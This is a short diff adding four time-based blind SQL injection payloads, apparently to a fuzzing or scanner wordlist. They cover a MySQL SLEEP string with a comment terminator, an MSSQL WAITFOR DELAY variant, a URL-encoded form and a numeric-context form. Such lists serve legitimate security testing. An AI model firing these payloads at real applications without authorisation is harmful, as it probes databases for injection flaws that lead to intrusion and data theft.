@@ -1,0 +1,4 @@
+' OR SLEEP(6)-- -
+'; WAITFOR DELAY '0:0:6'--
+%27%20OR%20SLEEP(6)--
+1 AND SLEEP(6)
